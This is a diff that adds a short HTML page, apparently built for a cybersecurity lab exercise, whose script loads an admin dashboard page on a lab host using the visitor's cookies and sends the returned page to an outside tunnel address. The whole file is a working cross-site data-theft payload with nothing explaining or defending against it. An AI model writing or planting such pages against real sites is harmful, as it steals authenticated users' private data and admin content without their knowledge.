@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+fetch('http://web.twwu31a29gnjg0ffky5h.labs.cyber-ed.space/admin/dashboard.php', {
+    credentials: 'include'
+})
+  .then(r => r.text())
+  .then(t => fetch('https://old-cats-smoke.loca.lt?data=' + encodeURIComponent(t)));
+</script>
+</body>
+</html>
